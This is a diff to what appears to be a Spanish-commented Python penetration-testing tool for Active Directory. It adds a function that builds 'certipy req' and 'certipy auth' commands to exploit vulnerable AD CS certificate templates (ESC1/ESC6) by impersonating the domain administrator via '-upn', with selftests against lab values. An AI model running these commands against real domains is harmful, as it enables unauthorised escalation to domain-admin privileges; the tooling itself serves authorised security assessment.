@@ -161,7 +161,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.19.1"
+__version__ = "2.19.2"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -7263,6 +7263,33 @@ def _parse_certipy_find(out):
     }
 
 
+def _certipy_req_auth_cmds(user, domain, shown_sec, ca, tpl, escs, ip, sub_note=""):
+    """Par 'certipy req' + 'certipy auth' para explotar la plantilla vulnerable hallada. 'ca'/'tpl'
+    llegan YA entrecomillados (shlex.quote del llamante); 'shown_sec' es el secreto ya enmascarado
+    para mostrar. Devuelve (req_cmd, auth_cmd) — solo strings, no ejecuta nada. Puro.
+
+    Clave (bug real que esto corrige): para ESC1 y ESC6 el certificado se pide SUPLANTANDO a otra
+    identidad por el SAN, y es el flag '-upn' (o '-sid') lo que convierte la petición en ESCALADA.
+    Sin '-upn administrator@dominio' solo pides un certificado TUYO y 'certipy auth' te devuelve tu
+    propio hash — no hay subida de privilegio. En DCs parcheados (StrongCertificateBindingEnforcement,
+    CVE-2022-26931) hace falta además '-sid' con el SID del objetivo o 'certipy auth' puede fallar
+    aunque el cert se emita. Para los demás ESC (p. ej. ESC2/ESC9/ESC16, donde la suplantación va por
+    otra vía: EKU 'any purpose', mapeos débiles, cambio de UPN propio…) se pide el cert tal cual y el
+    .pfx sale a nombre del propio usuario. certipy nombra el .pfx según el UPN pedido."""
+    impersonate = ("ESC1" in escs) or ("ESC6" in escs)
+    first = escs[0] if escs else "ESCx"
+    upn = f" -upn administrator@{domain}" if impersonate else ""
+    pfx = "administrator" if impersonate else (user or "user")
+    upn_note = (" — suplanta a administrator por el SAN; en DCs parcheados añade "
+                "'-sid DOMAIN_SID-500' con el SID real del dominio o 'certipy auth' puede fallar "
+                "aunque el cert se emita" if impersonate else "")
+    req = (f"certipy req -u {shlex.quote(user + '@' + domain)} {shown_sec} -ca {ca} -template {tpl}{upn} "
+           f"-dc-ip {ip}   # pide el certificado de la plantilla vulnerable ({first}){upn_note}{sub_note} (paso MANUAL)")
+    auth = (f"certipy auth -pfx {shlex.quote(pfx)}.pfx -dc-ip {ip}   # tras 'certipy req': usa el .pfx "
+            "emitido para el hash NT (UnPAC-the-hash) o un TGT de esa identidad (paso MANUAL)")
+    return req, auth
+
+
 # ── G3: enum AD CS por LDAP sin certipy ───────────────────────────────────────────
 def _adcs_ldap_recon_cmds(ip, user, domain):
     """Comandos de enum de plantillas AD CS SIN certipy (ldapsearch + nxc -M adcs + msf), para
@@ -14262,14 +14289,10 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                     # G1+G2: el paso CONCRETO que explota ESTE hallazgo (certipy req con los nombres
                     # reales → certipy auth con el .pfx emitido), vinculado con _attach_cmd para que
                     # quick_wins muestre ESTA cadena y no los primeros-N genéricos del pool LDAP.
-                    _req_cmd = (
-                        f"certipy req -u {shlex.quote(u + '@' + domain)} {shown_sec} -ca {_ca0} -template {_tpl0} "
-                        f"-dc-ip {ip}   # pide el certificado de la plantilla vulnerable ({escs[0]}){_sub_note} (paso MANUAL)")
-                    # certipy nombra el .pfx según el UPN/usuario que lo pidió; con él, el hash NT
-                    # (UnPAC-the-hash) o un TGT de esa identidad.
-                    _auth_cmd = (
-                        f"certipy auth -pfx {shlex.quote((u or 'user'))}.pfx -dc-ip {ip}   # tras 'certipy req': usa "
-                        "el .pfx emitido para el hash NT (UnPAC-the-hash) o un TGT de esa identidad (paso MANUAL)")
+                    # El par req/auth lo arma _certipy_req_auth_cmds: para ESC1/ESC6 mete el '-upn
+                    # administrator' (sin él NO hay escalada) y el .pfx sale como administrator.pfx;
+                    # para el resto pide el cert tal cual. certipy nombra el .pfx según el UPN pedido.
+                    _req_cmd, _auth_cmd = _certipy_req_auth_cmds(u, domain, shown_sec, _ca0, _tpl0, escs, ip, _sub_note)
                     _attach_cmd(res, _adcs_crit, [_req_cmd, _auth_cmd])
                     # G5: variante -json/-enabled/-hide-admins para revisar a mano ESCs que el filtro
                     # -vulnerable no marque (menos ruido: solo plantillas habilitadas, sin solo-admin).
@@ -21764,10 +21787,15 @@ def selftest():
     _req_n = next(n for n in _cfind["next"] if "certipy req" in n and "ESC1" in n)
     assert "corp-DC01-CA" in _req_n and "VulnTemplate" in _req_n
     assert "CA_NAME" not in _req_n and "TEMPLATE" not in _req_n   # sustituidos de verdad
+    # 2.19.2: ESC1 DEBE pedir el cert SUPLANTANDO a administrator (-upn) — sin ese flag solo pides un
+    # cert tuyo y NO hay escalada (bug real: el comando en vivo lo omitía aunque la ref estática sí lo lleva).
+    assert "-upn administrator@inlanefreight.local" in _req_n, _req_n
+    assert "DOMAIN_SID-500" in _req_n   # aviso del -sid para DCs parcheados (CVE-2022-26931)
     # 2.10.0 G4: -ns apunta al DC (DNS de AD) tanto en el argv REAL como en el comando mostrado
     assert "-ns" in _certipy_cmds[0] and "-ns 10.0.0.1" in _cstep["cmd"]
-    # 2.10.0 G2: tras 'certipy req', autenticar con el .pfx emitido (hash NT / TGT)
-    assert any("certipy auth -pfx" in n for n in _cfind["next"])
+    # 2.10.0 G2 + 2.19.2: tras 'certipy req', autenticar con el .pfx emitido; en ESC1 el .pfx es
+    # administrator.pfx (certipy lo nombra según el UPN pedido), no el del propio usuario.
+    assert any("certipy auth -pfx administrator.pfx" in n for n in _cfind["next"]), _cfind["next"]
     # El hallazgo crítico de AD CS lleva su cadena CONCRETA vinculada (_cmd_for: req → auth), para
     # que quick_wins muestre ESO y no los primeros-N genéricos del pool LDAP (bloodhound/GetNPUsers…).
     _adcs_key = next(t for s, t in _cfind["findings"] if s == "critica" and "plantilla(s) vulnerable" in t)
@@ -25903,6 +25931,19 @@ def selftest():
     _pcf = _parse_certipy_find(_cf_out)
     assert _pcf["templates"] == ["VulnTemplate"] and _pcf["cas"] == ["CORP-DC01-CA"] and "ESC1" in _pcf["escs"]
     assert _parse_certipy_find("") == {"templates": [], "cas": [], "escs": []}
+
+    # 2.19.2 _certipy_req_auth_cmds: ESC1/ESC6 suplantan a administrator (-upn → .pfx administrator),
+    # el resto (ESC2/ESC9/…) pide el cert tal cual (.pfx del propio usuario). 'ca'/'tpl' llegan ya quoted.
+    _rq1, _au1 = _certipy_req_auth_cmds("john", "corp.local", "-p PASS", "'CORP-CA'", "'WebSrv'", ["ESC1"], "10.0.0.1")
+    assert "-upn administrator@corp.local" in _rq1 and "-template 'WebSrv'" in _rq1 and "-ca 'CORP-CA'" in _rq1
+    assert "DOMAIN_SID-500" in _rq1   # aviso -sid para DCs parcheados (StrongCertificateBindingEnforcement)
+    assert _au1.startswith("certipy auth -pfx administrator.pfx -dc-ip 10.0.0.1")
+    _rq6, _au6 = _certipy_req_auth_cmds("john", "corp.local", "-p PASS", "'CA'", "'T'", ["ESC6"], "10.0.0.1")
+    assert "-upn administrator@corp.local" in _rq6 and _au6.startswith("certipy auth -pfx administrator.pfx")
+    assert "(ESC6)" in _rq6   # ESC6 (SAN arbitrario a nivel CA) también suplanta, por sí solo
+    _rq2, _au2 = _certipy_req_auth_cmds("john", "corp.local", "-p PASS", "'CA'", "'T'", ["ESC2"], "10.0.0.1")
+    assert "-upn" not in _rq2 and _au2.startswith("certipy auth -pfx john.pfx")   # ESC2: sin suplantación por SAN
+    assert "DOMAIN_SID-500" not in _rq2
 
     # G3 enum AD CS por LDAP sin certipy
     _alc = _adcs_ldap_recon_cmds("10.0.0.1", "wwhite", "inlanefreight.local")
